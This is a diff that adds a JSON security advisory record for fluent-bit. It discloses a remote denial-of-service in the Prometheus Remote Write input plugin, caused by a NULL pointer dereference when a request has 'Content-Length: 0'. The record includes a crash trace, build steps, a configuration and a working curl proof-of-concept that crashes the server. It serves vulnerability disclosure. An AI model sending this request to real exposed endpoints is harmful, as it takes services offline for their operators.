@@ -1,0 +1,36 @@
+{
+  "modified": "2025-02-26T17:37:42Z",
+  "published": "2025-02-26T17:37:42Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-pj57-h8rx-jw5m",
+  "details": "### Summary\r\n\r\nWhen Prometheus Remote Write input plugin is running and listening on an IP:port, We can send a packet with `Content-Length: 0` and it crashes the server. Improper handling of case when `Content-Length` is `0` allows user with access to the endpoint, to perform a remote Denial of service attack. This attack is highly reproducable and attacker can repeat it any times he wants.\r\n\r\n### Details\r\n\r\nThe crash occurs because `Content-Length: 0` is not properly handled and this causes a `NULL pointer dereference` causing a crash. The stack trace for the crash is given below:\r\n\r\n```bash\r\n2024/10/08 13:04:49] [ info] [fluent bit] version=3.1.9, commit=, pid=1615440\r\n[2024/10/08 13:04:49] [ info] [storage] ver=1.5.2, type=memory, sync=normal, checksum=off, max_chunks_up=128\r\n[2024/10/08 13:04:49] [ info] [cmetrics] version=0.9.6\r\n[2024/10/08 13:04:49] [ info] [ctraces ] version=0.5.6\r\n[2024/10/08 13:04:49] [ info] [input:prometheus_remote_write:prometheus_remote_write.0] initializing\r\n[2024/10/08 13:04:49] [ info] [input:prometheus_remote_write:prometheus_remote_write.0] storage_strategy='memory' (memory only)\r\n[2024/10/08 13:04:49] [ info] [input:prometheus_remote_write:prometheus_remote_write.0] listening on 127.0.0.1:8080\r\n[2024/10/08 13:04:49] [ info] [sp] stream processor started\r\n[2024/10/08 13:04:49] [ info] [output:stdout:stdout.0] worker #0 started\r\n[2024/10/08 13:05:00] [engine] caught signal (SIGSEGV)\r\n#0  0x5d787552add5      in  cfl_sds_len() at lib/cfl/src/cfl_sds.c:90\r\n#1  0x5d78750606bb      in  process_payload_metrics_ng() at plugins/in_prometheus_remote_write/prom_rw_prot.c:435\r\n#2  0x5d78750608d6      in  prom_rw_prot_handle_ng() at plugins/in_prometheus_remote_write/prom_rw_prot.c:480\r\n#3  0x5d7875452ca4      in  flb_http_server_client_activity_event_handler() at src/http_server/flb_http_server.c:391\r\n#4  0x5d7874dab7a9      in  flb_engine_start() at src/flb_engine.c:1041\r\n#5  0x5d7874d4454d      in  flb_lib_worker() at src/flb_lib.c:674\r\n#6  0x79075e894ac2      in  start_thread() at h:442\r\n#7  0x79075e92684f      in  ???() at :81\r\n#8  0xffffffffffffffff  in  ???() at ???:0\r\nAborted\r\n```\r\n\r\nThe `NULL pointer dereference` happens in the function `cfl_sds_len` when it tries to type-cast a NULL pointer into `struct cfl_sds *`.\r\n\r\n### PoC\r\n\r\n#### Compilation\r\n`fluent-bit` was compiled using the following commands and options:\r\n\r\n```bash\r\ncmake -DFLB_SHARED_LIB=No -DCMAKE_C_COMPILER=gcc -DCMAKE_CXX_COMPILER=g++ ..\r\nmake -j8 \r\n```\r\n\r\n#### Configuration\r\n\r\nWe use the default configuration given in documentation without any changes.\r\n``` txt\r\n[INPUT]\r\n    name prometheus_remote_write\r\n    listen 127.0.0.1\r\n    port 8080\r\n    uri /api/prom/push\r\n\r\n[OUTPUT]\r\n    name stdout\r\n    match *\r\n```\r\n\r\nNext we run `fluent-bit` using command:\r\n\r\n```bash\r\nbin/fluent-bit -c prom.conf\r\n```\r\n#### Crash\r\n\r\nWe send the following packet to cause a crash:\r\n\r\n```bash\r\n#!/bin/bash\r\ncurl --path-as-is -i -s -k -X $'POST' \\\r\n    -H $'Host: localhost:8080' -H $'Content-Length: 0' \\\r\n    --data-binary $'message \\\"RkFSQU46TUVHQUNIQVIweDAx==\\\"' \\\r\n    $'http://127.0.0.1:8080/api/prom/push'\r\n```\r\n\r\n### Impact\r\n\r\nIt is a Denial of Service vulnerability that can be exploited remotely. Anyone who has exposed the endpoint of `Prometheus Remote Write` can be victim of this attack.\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "fluent-bit",
+        "purl": "pkg:dhi/fluent-bit"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "3.1.9"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": ""
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/fluent/fluent-bit/security/advisories/GHSA-pj57-h8rx-jw5m"
+    }
+  ]
+}
